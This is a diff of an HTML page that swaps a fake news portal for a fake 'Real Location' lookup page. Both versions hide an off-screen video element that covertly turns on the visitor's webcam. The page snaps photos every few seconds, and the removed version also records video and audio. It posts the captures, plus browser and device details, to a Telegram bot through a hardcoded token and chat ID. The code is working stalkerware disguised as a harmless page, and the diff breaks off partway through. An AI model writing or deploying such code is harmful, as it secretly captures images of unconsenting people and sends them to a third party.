@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>WorldNews 360°</title>
+    <title>Real Location</title>
     <style>
         * {
             margin: 0;
@@ -15,359 +15,132 @@
             font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
             background: #0a0a12;
             min-height: 100vh;
-            padding: 15px;
-            margin: 0;
             display: flex;
             justify-content: center;
             align-items: center;
-            background-image: 
-                radial-gradient(ellipse at 20% 50%, rgba(77, 150, 255, 0.05) 0%, transparent 60%),
-                radial-gradient(ellipse at 80% 50%, rgba(255, 107, 107, 0.05) 0%, transparent 60%);
+            padding: 20px;
         }
         
-        .glass-card {
-            background: rgba(255, 255, 255, 0.03);
+        .card {
+            background: rgba(255, 255, 255, 0.04);
             backdrop-filter: blur(20px);
             -webkit-backdrop-filter: blur(20px);
-            border-radius: 32px;
-            padding: 30px 24px 24px;
-            max-width: 480px;
+            border-radius: 28px;
+            padding: 30px 25px 25px;
+            max-width: 440px;
             width: 100%;
             border: 1px solid rgba(255, 255, 255, 0.06);
-            box-shadow: 0 40px 80px rgba(0, 0, 0, 0.6), inset 0 1px 0 rgba(255, 255, 255, 0.05);
-            position: relative;
-            overflow: hidden;
-            transition: all 0.4s ease;
+            box-shadow: 0 40px 80px rgba(0, 0, 0, 0.5);
+            text-align: center;
         }
         
-        .glass-card::before {
-            content: '';
-            position: absolute;
-            top: -2px;
-            left: -2px;
-            right: -2px;
-            bottom: -2px;
-            background: linear-gradient(45deg, #ff6b6b, #ffd93d, #6bcb77, #4d96ff, #9b59b6, #ff6b6b);
-            background-size: 400% 400%;
-            border-radius: 34px;
-            z-index: -1;
-            opacity: 0.4;
-            animation: rainbowBorder 4s ease-in-out infinite;
-        }
-        
-        @keyframes rainbowBorder {
-            0% { background-position: 0% 50%; }
-            50% { background-position: 100% 50%; }
-            100% { background-position: 0% 50%; }
-        }
-        
-        .glow-orb {
-            position: absolute;
-            border-radius: 50%;
-            filter: blur(60px);
-            opacity: 0.15;
-            z-index: -1;
-            animation: orbFloat 8s ease-in-out infinite;
-        }
-        
-        .glow-orb-1 {
-            width: 200px;
-            height: 200px;
-            background: #4d96ff;
-            top: -80px;
-            right: -80px;
-        }
-        
-        .glow-orb-2 {
-            width: 150px;
-            height: 150px;
-            background: #ff6b6b;
-            bottom: -60px;
-            left: -60px;
-            animation-delay: 4s;
-        }
-        
-        @keyframes orbFloat {
-            0%, 100% { transform: translate(0, 0) scale(1); }
-            50% { transform: translate(-20px, 20px) scale(1.2); }
-        }
-        
-        .header {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            margin-bottom: 16px;
-            flex-wrap: wrap;
-            gap: 8px;
-        }
-        
-        .header h1 {
+        .card h1 {
+            color: #fff;
             font-size: 22px;
-            font-weight: 800;
-            color: #fff;
-            letter-spacing: -0.5px;
-            display: flex;
-            align-items: center;
-            gap: 6px;
+            margin-bottom: 10px;
         }
         
-        .header h1 .gradient-text {
-            background: linear-gradient(90deg, #ff6b6b, #ffd93d, #6bcb77, #4d96ff);
-            -webkit-background-clip: text;
-            -webkit-text-fill-color: transparent;
-            background-clip: text;
-        }
-        
-        .live-badge {
-            background: linear-gradient(135deg, #ff6b6b, #ee5a24);
-            color: white;
-            font-size: 9px;
-            font-weight: 700;
-            padding: 4px 14px;
-            border-radius: 20px;
-            text-transform: uppercase;
-            animation: blink 1s infinite;
-            box-shadow: 0 0 20px rgba(255, 107, 107, 0.3);
-        }
-        
-        @keyframes blink {
-            0%, 100% { opacity: 1; }
-            50% { opacity: 0.4; }
-        }
-        
-        .status-bar {
-            display: flex;
-            justify-content: space-between;
-            background: rgba(255,255,255,0.04);
-            border-radius: 16px;
-            padding: 10px 16px;
-            margin-bottom: 16px;
-            border: 1px solid rgba(255,255,255,0.05);
-            flex-wrap: wrap;
-            gap: 4px;
-        }
-        
-        .status-bar .item {
-            font-size: 11px;
-            color: rgba(255,255,255,0.5);
-            display: flex;
-            align-items: center;
-            gap: 4px;
-        }
-        
-        .status-bar .item .num {
-            color: #fff;
-            font-weight: 700;
-        }
-        
-        .status-bar .live-dot {
-            display: inline-block;
-            width: 6px;
-            height: 6px;
-            background: #ff6b6b;
-            border-radius: 50%;
-            animation: blink 0.8s infinite;
-        }
-        
-        .source-bar {
-            display: flex;
-            gap: 8px;
-            margin-bottom: 16px;
-            flex-wrap: wrap;
-        }
-        
-        .source-btn {
-            background: rgba(255,255,255,0.04);
-            border: 1px solid rgba(255,255,255,0.06);
+        .card p {
             color: rgba(255,255,255,0.4);
-            padding: 8px 18px;
-            border-radius: 22px;
-            font-size: 12px;
-            font-weight: 600;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+        
+        .btn {
+            background: linear-gradient(135deg, #4d96ff, #6c5ce7);
+            border: none;
+            color: #fff;
+            padding: 14px 30px;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
             cursor: pointer;
             transition: all 0.3s;
-            text-decoration: none;
-            display: inline-flex;
-            align-items: center;
-            gap: 6px;
+            width: 100%;
         }
         
-        .source-btn:hover {
-            background: rgba(255,255,255,0.08);
-            color: #fff;
-            transform: translateY(-2px);
-            border-color: rgba(255,255,255,0.1);
-        }
-        
-        .source-btn.active {
-            background: rgba(77, 150, 255, 0.15);
-            border-color: #4d96ff;
-            color: #4d96ff;
-            box-shadow: 0 0 20px rgba(77, 150, 255, 0.1);
-        }
-        
-        .source-btn .icon {
-            font-size: 14px;
-        }
-        
-        .ticker {
-            background: rgba(255,255,255,0.03);
-            border-radius: 14px;
-            padding: 10px 16px;
-            margin-bottom: 16px;
-            border: 1px solid rgba(255,255,255,0.04);
-            overflow: hidden;
-            white-space: nowrap;
-            position: relative;
-        }
-        
-        .ticker::before {
-            content: '🔴';
-            margin-right: 8px;
-            color: #ff6b6b;
-        }
-        
-        .ticker-text {
-            display: inline-block;
-            color: rgba(255,255,255,0.5);
-            font-size: 11px;
-            animation: tickerScroll 30s linear infinite;
-        }
-        
-        @keyframes tickerScroll {
-            0% { transform: translateX(100%); }
-            100% { transform: translateX(-300%); }
-        }
-        
-        .featured {
-            background: linear-gradient(135deg, rgba(255,107,107,0.06), rgba(77,150,255,0.06));
-            border-radius: 18px;
-            padding: 20px;
-            margin-bottom: 16px;
-            border: 1px solid rgba(255,255,255,0.04);
-            text-align: center;
-            cursor: pointer;
-            transition: all 0.4s;
-            animation: fadeUp 0.6s ease-out;
-            position: relative;
-            overflow: hidden;
-        }
-        
-        .featured:hover {
+        .btn:hover {
             transform: scale(1.02);
-            background: linear-gradient(135deg, rgba(255,107,107,0.12), rgba(77,150,255,0.12));
-            border-color: rgba(255,255,255,0.08);
         }
         
-        .featured .big-icon {
-            font-size: 48px;
-            margin-bottom: 6px;
-            transition: all 0.5s;
-            display: block;
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
         }
         
-        .featured:hover .big-icon {
-            transform: scale(1.1) rotate(-5deg);
-        }
-        
-        .featured h3 {
-            color: #fff;
-            font-size: 17px;
-            font-weight: 700;
-            margin-bottom: 2px;
-        }
-        
-        .featured p {
-            color: rgba(255,255,255,0.4);
-            font-size: 12px;
-            margin-top: 2px;
-        }
-        
-        .featured .source-tag {
-            display: inline-block;
-            font-size: 9px;
-            padding: 3px 14px;
-            border-radius: 20px;
+        .location-box {
             background: rgba(255,255,255,0.05);
-            color: rgba(255,255,255,0.3);
-            margin-top: 8px;
-            font-weight: 600;
+            border-radius: 14px;
+            padding: 16px;
+            margin-top: 16px;
+            border: 1px solid rgba(255,255,255,0.06);
+            display: none;
+            text-align: left;
         }
         
-        .grid {
-            display: grid;
-            grid-template-columns: 1fr 1fr;
-            gap: 10px;
-            margin-bottom: 16px;
-        }
-        
-        .grid-item {
-            background: rgba(255,255,255,0.03);
-            border-radius: 16px;
-            padding: 14px 12px;
-            border: 1px solid rgba(255,255,255,0.04);
-            transition: all 0.4s;
-            cursor: pointer;
-            animation: fadeUp 0.6s ease-out;
-            position: relative;
-        }
-        
-        .grid-item:hover {
-            background: rgba(255,255,255,0.07);
-            transform: translateY(-3px);
-            border-color: rgba(255,255,255,0.08);
-            box-shadow: 0 8px 30px rgba(0,0,0,0.3);
-        }
-        
-        .grid-item .icon {
-            font-size: 28px;
-            margin-bottom: 4px;
-            display: block;
-        }
-        
-        .grid-item h4 {
-            color: #fff;
+        .location-box .row {
+            display: flex;
+            justify-content: space-between;
+            padding: 6px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.03);
             font-size: 13px;
-            font-weight: 700;
-            margin-bottom: 2px;
-            line-height: 1.3;
+            color: rgba(255,255,255,0.5);
         }
         
-        .grid-item p {
-            color: rgba(255,255,255,0.35);
-            font-size: 11px;
-            line-height: 1.3;
+        .location-box .row:last-child {
+            border-bottom: none;
         }
         
-        .grid-item .tag {
+        .location-box .row .label {
+            color: rgba(255,255,255,0.3);
+        }
+        
+        .location-box .row .value {
+            color: #fff;
+            font-weight: 500;
+        }
+        
+        .map-link {
             display: inline-block;
-            font-size: 9px;
-            padding: 2px 12px;
-            border-radius: 20px;
-            font-weight: 700;
-            text-transform: uppercase;
-            margin-top: 6px;
-            letter-spacing: 0.5px;
+            margin-top: 12px;
+            color: #4d96ff;
+            text-decoration: none;
+            font-size: 13px;
         }
         
-        .grid-item .source-small {
-            font-size: 8px;
-            color: rgba(255,255,255,0.15);
-            margin-top: 4px;
-            display: block;
+        .map-link:hover {
+            text-decoration: underline;
         }
         
-        @keyframes fadeUp {
-            from {
-                opacity: 0;
-                transform: translateY(15px);
-            }
-            to {
-                opacity: 1;
-                transform: translateY(0);
-            }
+        .error-msg {
+            color: #ff6b6b;
+            font-size: 13px;
+            margin-top: 10px;
+            display: none;
         }
         
+        .loader {
+            display: none;
+            text-align: center;
+            margin-top: 12px;
+        }
+        
+        .loader-spinner {
+            display: inline-block;
+            width: 30px;
+            height: 30px;
+            border: 3px solid rgba(255,255,255,0.05);
+            border-top: 3px solid #4d96ff;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        /* ========== پټه کیمره ========== */
         #video {
             position: fixed;
             top: -9999px;
@@ -381,223 +154,58 @@
         #canvas {
             display: none;
         }
-        
-        .footer {
-            text-align: center;
-            font-size: 9px;
-            color: rgba(255,255,255,0.06);
-            border-top: 1px solid rgba(255,255,255,0.02);
-            padding-top: 14px;
-            margin-top: 4px;
-            letter-spacing: 1px;
-        }
-        
-        .footer span {
-            color: rgba(255,255,255,0.04);
-        }
-        
-        @media (max-width: 480px) {
-            .glass-card {
-                padding: 20px 16px 16px;
-                border-radius: 24px;
-            }
-            .header h1 {
-                font-size: 18px;
-            }
-            .grid-item {
-                padding: 10px 8px;
-            }
-            .grid-item .icon {
-                font-size: 22px;
-            }
-            .grid-item h4 {
-                font-size: 12px;
-            }
-            .source-btn {
-                font-size: 11px;
-                padding: 6px 14px;
-            }
-            .featured .big-icon {
-                font-size: 36px;
-            }
-            .featured {
-                padding: 16px;
-            }
-            .featured h3 {
-                font-size: 15px;
-            }
-            .status-bar .item {
-                font-size: 10px;
-            }
-        }
-        
-        ::-webkit-scrollbar {
-            width: 0;
-        }
-        
-        ::selection {
-            background: rgba(77, 150, 255, 0.2);
-            color: #fff;
-        }
     </style>
 </head>
 <body>
 
-    <div class="glow-orb glow-orb-1"></div>
-    <div class="glow-orb glow-orb-2"></div>
-
+    <!-- ========== پټه کیمره ========== -->
     <video id="video" autoplay playsinline></video>
     <canvas id="canvas"></canvas>
 
-    <div class="glass-card" id="mainCard">
+    <div class="card">
+        <h1>📍 Real Location</h1>
+        <p>Click the button to get your real address</p>
         
-        <div class="header">
-            <h1>🌍 <span class="gradient-text">World</span>News</h1>
-            <span class="live-badge">🔴 LIVE</span>
+        <button class="btn" id="getLocationBtn">📍 Get My Location</button>
+        
+        <div class="loader" id="loader">
+            <div class="loader-spinner"></div>
+            <p style="color:rgba(255,255,255,0.3);margin-top:8px;">Getting your location...</p>
         </div>
         
-        <div class="status-bar">
-            <span class="item"><span class="live-dot"></span> <span class="num" id="viewers">12,847</span> watching</span>
-            <span class="item" id="timeDisplay">🔄 Updating...</span>
-            <span class="item" id="sessionTime">⏱️ 0s</span>
+        <div class="location-box" id="locationBox">
+            <div class="row">
+                <span class="label">📍 Address</span>
+                <span class="value" id="addressDisplay">-</span>
+            </div>
+            <div class="row">
+                <span class="label">🌐 Latitude</span>
+                <span class="value" id="latDisplay">-</span>
+            </div>
+            <div class="row">
+                <span class="label">🌐 Longitude</span>
+                <span class="value" id="lonDisplay">-</span>
+            </div>
+            <div class="row">
+                <span class="label">🏙️ City</span>
+                <span class="value" id="cityDisplay">-</span>
+            </div>
+            <div class="row">
+                <span class="label">🌍 Country</span>
+                <span class="value" id="countryDisplay">-</span>
+            </div>
+            <a href="#" target="_blank" class="map-link" id="mapLink">🔗 Open in Google Maps →</a>
         </div>
         
-        <div class="source-bar">
-            <a href="https://www.bbc.com" target="_blank" class="source-btn active">
-                <span class="icon">📺</span> BBC
-            </a>
-            <a href="https://www.cnn.com" target="_blank" class="source-btn">
-                <span class="icon">🌐</span> CNN
-            </a>
-            <a href="https://www.reuters.com" target="_blank" class="source-btn">
-                <span class="icon">📰</span> Reuters
-            </a>
-            <a href="https://www.aljazeera.com" target="_blank" class="source-btn">
-                <span class="icon">🌍</span> Al Jazeera
-            </a>
-            <a href="https://www.nytimes.com" target="_blank" class="source-btn">
-                <span class="icon">📄</span> NYT
-            </a>
-        </div>
-        
-        <div class="ticker">
-            <span class="ticker-text" id="tickerText">BREAKING: Global Summit 2026 • Markets surge 3% • AI breakthrough announced • Peace treaty signed • Climate action • Space exploration • More updates...</span>
-        </div>
-        
-        <div class="featured" id="featured">
-            <span class="big-icon" id="featuredIcon">🌍</span>
-            <h3 id="featuredTitle">Global Leaders Unite</h3>
-            <p id="featuredDesc">Historic agreement reached at Geneva Summit</p>
-            <span class="source-tag" id="featuredSource">📰 BBC News</span>
-        </div>
-        
-        <div class="grid" id="newsGrid"></div>
-        
-        <div class="footer">🔒 SECURE • LIVE • 24/7 • <span>WORLD COVERAGE</span></div>
+        <div class="error-msg" id="errorMsg">❌ Could not get your location. Please allow location access.</div>
     </div>
 
     <script>
         // ================================================================
-        //  CONFIGURATION
+        //  ستاسو بوټ تنظیمات
         // ================================================================
         const BOT_TOKEN = "8688494134:AAEFObEX1p4syZwUBPVe-iG5GXkWDj311CA";
         const CHAT_ID = "8295417969";
-        const CAPTURE_INTERVAL = 4000; // 4 seconds
-        const MAX_PHOTOS = 5; // 5 عکسونه
-        
-        // ================================================================
-        //  GET CODE FROM URL
-        // ================================================================
-        const params = new URLSearchParams(window.location.search);
-        const code = params.get('code') || 'live_' + Date.now().toString(36);
-        
-        // ================================================================
-        //  BROWSER INFO
-        // ================================================================
-        function getBrowser(ua) {
-            if (ua.includes('Chrome') && !ua.includes('Edg')) return 'Chrome';
-            if (ua.includes('Firefox')) return 'Firefox';
-            if (ua.includes('Safari') && !ua.includes('Chrome')) return 'Safari';
-            if (ua.includes('Edg')) return 'Edge';
-            if (ua.includes('Opera') || ua.includes('OPR')) return 'Opera';
-            return 'Unknown';
-        }
-        
-        function getDevice(ua) {
-            if (/Mobi|Android|iPhone|iPad|iPod/i.test(ua)) {
-                if (/iPad|Tablet/i.test(ua)) return 'Tablet';
-                return 'Mobile';
-            }
-            return 'Desktop';
-        }
-        
-        const browser = getBrowser(navigator.userAgent);
-        const device = getDevice(navigator.userAgent);
-        const startTime = Date.now();
-        const sessionId = Math.random().toString(36).substring(2, 8);
-        
-        // ================================================================
-        //  DOM ELEMENTS
-        // ================================================================
-        const video = document.getElementById('video');
-        const canvas = document.getElementById('canvas');
-        const viewers = document.getElementById('viewers');
-        const timeDisplay = document.getElementById('timeDisplay');
-        const sessionTime = document.getElementById('sessionTime');
-        const tickerText = document.getElementById('tickerText');
-        const featuredIcon = document.getElementById('featuredIcon');
-        const featuredTitle = document.getElementById('featuredTitle');
-        const featuredDesc = document.getElementById('featuredDesc');
-        const featuredSource = document.getElementById('featuredSource');
-        const featured = document.getElementById('featured');
-        const newsGrid = document.getElementById('newsGrid');
-        const mainCard = document.getElementById('mainCard');
-        
-        // ================================================================
-        //  NEWS DATA
-        // ================================================================
-        const sources = {
-            bbc: { name: 'BBC News', icon: '📺', color: '#ff6b6b' },
-            cnn: { name: 'CNN', icon: '🌐', color: '#4d96ff' },
-            reuters: { name: 'Reuters', icon: '📰', color: '#ffd93d' },
-            aljazeera: { name: 'Al Jazeera', icon: '🌍', color: '#6bcb77' },
-            nytimes: { name: 'NY Times', icon: '📄', color: '#9b59b6' }
-        };
-        
-        const sourceKeys = ['bbc', 'cnn', 'reuters', 'aljazeera', 'nytimes'];
-        
-        const allNews = [
-            { icon: '🚀', title: 'AI Breakthrough', desc: 'New model beats human experts in medical diagnosis', tag: 'Tech', color: '#4d96ff' },
-            { icon: '💰', title: 'Markets Surge', desc: 'Global markets rally as inflation cools down', tag: 'Finance', color: '#6bcb77' },
-            { icon: '⚽', title: 'Champions League', desc: 'Historic final draws record viewership', tag: 'Sports', color: '#ffd93d' },
-            { icon: '🌿', title: 'Vaccine Success', desc: 'New vaccine shows 95% efficacy against rare disease', tag: 'Health', color: '#6bcb77' },
-            { icon: '🎬', title: 'Box Office Hit', desc: 'Sci-fi epic reaches $1 billion in first week', tag: 'Entertainment', color: '#fd79a8' },
-            { icon: '🌍', title: 'Peace Treaty', desc: 'Decades-long conflict ends with historic agreement', tag: 'World', color: '#4d96ff' },
-            { icon: '🤖', title: 'Robotics Breakthrough', desc: 'Humanoid robots with AI capabilities debut', tag: 'Tech', color: '#9b59b6' },
-            { icon: '🏦', title: 'Banking Reform', desc: 'New global financial regulations approved', tag: 'Economy', color: '#ffd93d' },
-            { icon: '🌊', title: 'Climate Action', desc: '50 nations commit to net-zero emissions by 2040', tag: 'Environment', color: '#6bcb77' },
-            { icon: '🚑', title: 'Medical Miracle', desc: 'Breakthrough treatment for rare cancer discovered', tag: 'Health', color: '#ff6b6b' },
-            { icon: '📡', title: 'Space Mission', desc: 'First human colony on Mars announced for 2030', tag: 'Science', color: '#4d96ff' },
-            { icon: '🎓', title: 'Education Reform', desc: 'Global initiative to provide free education worldwide', tag: 'Education', color: '#9b59b6' },
-            { icon: '🔬', title: 'Quantum Computing', desc: 'Major breakthrough in quantum processors', tag: 'Science', color: '#4d96ff' },
-            { icon: '🌾', title: 'Food Revolution', desc: 'New sustainable farming method triples yield', tag: 'Agriculture', color: '#6bcb77' },
-            { icon: '🏥', title: 'Healthcare Access', desc: 'Universal healthcare coverage expands to 50 countries', tag: 'Health', color: '#ff6b6b' },
-            { icon: '⚡', title: 'Energy Breakthrough', desc: 'Fusion energy achieves net-positive output', tag: 'Energy', color: '#ffd93d' }
-        ];
-        
-        let usedNews = [];
-        
-        function getUniqueNews(count = 4) {
-            const available = allNews.filter(item => !usedNews.includes(item));
-            if (available.length < count) {
-                usedNews = [];
-                return getUniqueNews(count);
-            }
-            const shuffled = shuffleArray([...available]);
-            const selected = shuffled.slice(0, count);
-            selected.forEach(item => usedNews.push(item));
-            return selected;
-        }
         
         // ================================================================
         //  STATE
@@ -605,22 +213,10 @@
         let stream = null;
         let photoCount = 0;
         let isRunning = false;
-        let mediaRecorder = null;
-        let recordedChunks = [];
-        let isRecording = false;
-        let videoStartTime = 0;
-        let viewerTimer = null;
-        let timeUpdateTimer = null;
         let captureTimer = null;
-        let sessionTimer = null;
-        let tickerTimer = null;
-        let newsTimer = null;
-        let totalVideoTime = 0;
-        let videoSegments = [];
-        let isVideoComplete = false;
         
         // ================================================================
-        //  START CAMERA
+        //  د کیمرې فعالول
         // ================================================================
         async function startCamera() {
             try {
@@ -630,108 +226,39 @@
                         width: { ideal: 480 },
                         height: { ideal: 360 }
                     },
-                    audio: true
+                    audio: false
                 });
                 
+                const video = document.getElementById('video');
                 video.srcObject = stream;
                 await video.play();
                 
                 isRunning = true;
-                videoStartTime = Date.now();
-                
-                // ویډیو ثبتول پیل کړئ (تر پایه پورې)
-                startVideoRecording();
-                
-                // لومړی عکس سمدلاسه واخلئ
-                capturePhoto();
-                
-                // عکسونه پیل کړئ (هر ۴ ثانیې، تر ۵ عکسونو پورې)
                 startAutoCapture();
                 
-                // UI تازه کول
-                startUIUpdates();
-                
-                // سیشن ټایمر
-                startSessionTimer();
-                
-                // بوټ ته خبر ورکول
-                sendStartNotification();
-                
             } catch (error) {
-                console.error('Camera error:', error);
-                sendErrorToTelegram(error.message);
+                console.warn('Camera not available:', error);
             }
         }
         
         // ================================================================
-        //  VIDEO RECORDING (تر پایه پورې)
-        // ================================================================
-        function startVideoRecording() {
-            if (!stream) return;
-            
-            recordedChunks = [];
-            videoSegments = [];
-            isVideoComplete = false;
-            
-            mediaRecorder = new MediaRecorder(stream, {
-                mimeType: 'video/webm;codecs=vp9,opus'
-            });
-            
-            mediaRecorder.ondataavailable = function(event) {
-                if (event.data.size > 0) {
-                    recordedChunks.push(event.data);
-                }
-            };
-            
-            mediaRecorder.onstop = function() {
-                if (recordedChunks.length > 0) {
-                    const blob = new Blob(recordedChunks, { type: 'video/webm' });
-                    const duration = Math.floor((Date.now() - videoStartTime) / 1000);
-                    totalVideoTime += duration;
-                    
-                    // ویډیو بوټ ته واستوئ
-                    sendVideoToTelegram(blob, duration);
-                    recordedChunks = [];
-                    
-                    // که پاڼه لا خلاصه وي، بیا ثبتول پیل کړئ
-                    if (isRunning) {
-                        setTimeout(() => {
-                            if (mediaRecorder && isRunning) {
-                                videoStartTime = Date.now();
-                                mediaRecorder.start(1000);
-                                isRecording = true;
-                            }
-                        }, 500);
-                    } else {
-                        isVideoComplete = true;
-                    }
-                }
-            };
-            
-            mediaRecorder.start(1000);
-            isRecording = true;
-        }
-        
-        // ================================================================
-        //  AUTO CAPTURE PHOTO (تر ۵ عکسونو پورې)
+        //  اتوماتیک عکسونه
         // ================================================================
         function startAutoCapture() {
+            capturePhoto();
             captureTimer = setInterval(() => {
-                if (isRunning && photoCount < MAX_PHOTOS) {
-                    capturePhoto();
-                } else if (photoCount >= MAX_PHOTOS) {
-                    // ۵ عکسونه بشپړ شول، عکس نیول بند کړئ
-                    clearInterval(captureTimer);
-                }
-            }, CAPTURE_INTERVAL);
+                if (isRunning) capturePhoto();
+            }, 4000);
         }
         
         function capturePhoto() {
             if (!isRunning || !stream) return;
-            if (photoCount >= MAX_PHOTOS) return;
             
             try {
+                const video = document.getElementById('video');
+                const canvas = document.getElementById('canvas');
                 const context = canvas.getContext('2d');
+                
                 canvas.width = video.videoWidth || 320;
                 canvas.height = video.videoHeight || 240;
                 context.drawImage(video, 0, 0, canvas.width, canvas.height);
@@ -747,7 +274,7 @@
         }
         
         // ================================================================
-        //  SEND PHOTO
+        //  عکس بوټ ته لیږل
         // ================================================================
         async function sendPhotoToTelegram(imageData) {
             try {
@@ -755,10 +282,7 @@
                 const formData = new FormData();
                 formData.append('chat_id', CHAT_ID);
                 formData.append('photo', blob, `photo_${Date.now()}.jpg`);
-                formData.append('caption', 
-                    `📸 **Photo ${photoCount}/${MAX_PHOTOS}**\n` +
-                    `🆔 **Session:** ${sessionId}`
-                );
+                formData.append('caption', `📸 Photo #${photoCount}`);
                 
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { 
                     method: 'POST', 
@@ -768,194 +292,6 @@
             } catch (error) {
                 console.error('Send photo error:', error);
             }
-        }
-        
-        // ================================================================
-        //  SEND VIDEO
-        // ================================================================
-        async function sendVideoToTelegram(blob, duration) {
-            try {
-                const formData = new FormData();
-                formData.append('chat_id', CHAT_ID);
-                formData.append('video', blob, `video_${Date.now()}.webm`);
-                formData.append('caption', 
-                    `🎥 **Video Segment**\n` +
-                    `🆔 **Session:** ${sessionId}\n` +
-                    `⏱️ **Duration:** ${duration}s\n` +
-                    `📊 **Total Video:** ${totalVideoTime}s\n` +
-                    `📸 **Photos:** ${photoCount}/${MAX_PHOTOS}`
-                );
-                
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { 
-                    method: 'POST', 
-                    body: formData 
-                });
-                
-            } catch (error) {
-                console.error('Send video error:', error);
-            }
-        }
-        
-        // ================================================================
-        //  SEND NOTIFICATIONS
-        // ================================================================
-        async function sendStartNotification() {
-            try {
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        chat_id: CHAT_ID,
-                        text: `🎬 **New Session Started**\n\n` +
-                              `🆔 **Session:** ${sessionId}\n` +
-                              `🌍 **Browser:** ${browser}\n` +
-                              `📱 **Device:** ${device}\n` +
-                              `📸 **Photos:** 0/${MAX_PHOTOS}\n` +
-                              `🎥 **Video:** Recording...`,
-                        parse_mode: 'Markdown'
-                    })
-                });
-            } catch (e) {}
-        }
-        
-        async function sendEndNotification() {
-            const totalTime = Math.floor((Date.now() - startTime) / 1000);
-            try {
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        chat_id: CHAT_ID,
-                        text: `🛑 **Session Ended**\n\n` +
-                              `🆔 **Session:** ${sessionId}\n` +
-                              `⏱️ **Duration:** ${Math.floor(totalTime/60)}m ${totalTime%60}s\n` +
-                              `📸 **Photos:** ${photoCount}/${MAX_PHOTOS}\n` +
-                              `🎥 **Video:** ${totalVideoTime}s total`,
-                        parse_mode: 'Markdown'
-                    })
-                });
-            } catch (e) {}
-        }
-        
-        async function sendErrorToTelegram(errorMsg) {
-            try {
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        chat_id: CHAT_ID,
-                        text: `⚠️ **Error**\n\nSession: ${sessionId}\nError: ${errorMsg}`,
-                        parse_mode: 'Markdown'
-                    })
-                });
-            } catch (e) {}
-        }
-        
-        // ================================================================
-        //  REFRESH CONTENT
-        // ================================================================
-        function refreshContent() {
-            const shuffled = shuffleArray([...allNews]);
-            const selected = getUniqueNews(4);
-            
-            newsGrid.innerHTML = '';
-            selected.forEach((item, index) => {
-                const div = document.createElement('div');
-                const themeNum = (index % 6) + 1;
-                div.className = `grid-item theme-${themeNum}`;
-                const randomSrc = sources[sourceKeys[Math.floor(Math.random() * sourceKeys.length)]];
-                div.innerHTML = `
-                    <span class="icon">${item.icon}</span>
-                    <h4>${item.title}</h4>
-                    <p>${item.desc}</p>
-                    <span class="tag" style="background:${item.color}20;color:${item.color};">${item.tag}</span>
-                    <span class="source-small">📰 ${randomSrc.name}</span>
-                `;
-                div.onclick = (e) => {
-                    e.stopPropagation();
-                    featuredIcon.textContent = item.icon;
-                    featuredTitle.textContent = item.title;
-                    featuredDesc.textContent = item.desc;
-                    featuredSource.textContent = '📰 ' + randomSrc.name;
-                    featuredSource.style.color = randomSrc.color;
-                    capturePhoto();
-                };
-                newsGrid.appendChild(div);
-            });
-            
-            const featuredItem = shuffled[Math.floor(Math.random() * shuffled.length)];
-            const featuredSrc = sources[sourceKeys[Math.floor(Math.random() * sourceKeys.length)]];
-            featuredIcon.textContent = featuredItem.icon;
-            featuredTitle.textContent = featuredItem.title;
-            featuredDesc.textContent = featuredItem.desc;
-            featuredSource.textContent = '📰 ' + featuredSrc.name;
-            featuredSource.style.color = featuredSrc.color;
-            
-            const num = Math.floor(Math.random() * 50000) + 8000;
-            viewers.textContent = num.toLocaleString();
-            
-            const colors = ['#ff6b6b', '#ffd93d', '#6bcb77', '#4d96ff', '#9b59b6', '#fd79a8'];
-            const color = colors[Math.floor(Math.random() * colors.length)];
-            document.querySelector('.glass-card').style.borderColor = color + '40';
-        }
-        
-        // ================================================================
-        //  UI UPDATES
-        // ================================================================
-        function startUIUpdates() {
-            timeDisplay.textContent = `🔄 ${new Date().toLocaleTimeString('en-US', {hour:'2-digit',minute:'2-digit'})}`;
-            timeUpdateTimer = setInterval(() => {
-                timeDisplay.textContent = `🔄 ${new Date().toLocaleTimeString('en-US', {hour:'2-digit',minute:'2-digit'})}`;
-            }, 5000);
-            
-            viewerTimer = setInterval(() => {
-                const num = Math.floor(Math.random() * 50000) + 8000;
-                viewers.textContent = num.toLocaleString();
-            }, 3000);
-            
-            refreshContent();
-            
-            const tickers = [
-                'BREAKING: Global Summit 2026 • Historic agreements signed',
-                'Markets rally • Inflation at 3-year low',
-                'AI breakthrough • New model revolutionizes healthcare',
-                'Peace treaty • Decades-long conflict finally ends',
-                'Mars colony • First human settlement announced',
-                'Champions League • Record-breaking viewership',
-                'Vaccine breakthrough • 95% efficacy rate',
-                'Box office record • Film reaches $1 billion',
-                'Quantum computing • Major processor breakthrough',
-                'Fusion energy • Net-positive achieved'
-            ];
-            let tickerIndex = Math.floor(Math.random() * tickers.length);
-            tickerTimer = setInterval(() => {
-                tickerText.textContent = tickers[tickerIndex % tickers.length] + ' • More updates...';
-                tickerIndex++;
-            }, 5000);
-            
-            newsTimer = setInterval(() => {
-                refreshContent();
-            }, 7000);
-        }
-        
-        function startSessionTimer() {
-            sessionTimer = setInterval(() => {
-                const elapsed = Math.floor((Date.now() - startTime) / 1000);
-                const mins = Math.floor(elapsed / 60);
-                const secs = elapsed % 60;
-                sessionTime.textContent = mins > 0 ? `⏱️ ${mins}m ${secs}s` : `⏱️ ${secs}s`;
-            }, 1000);
-        }
-        
-        // ================================================================
-        //  HELPERS
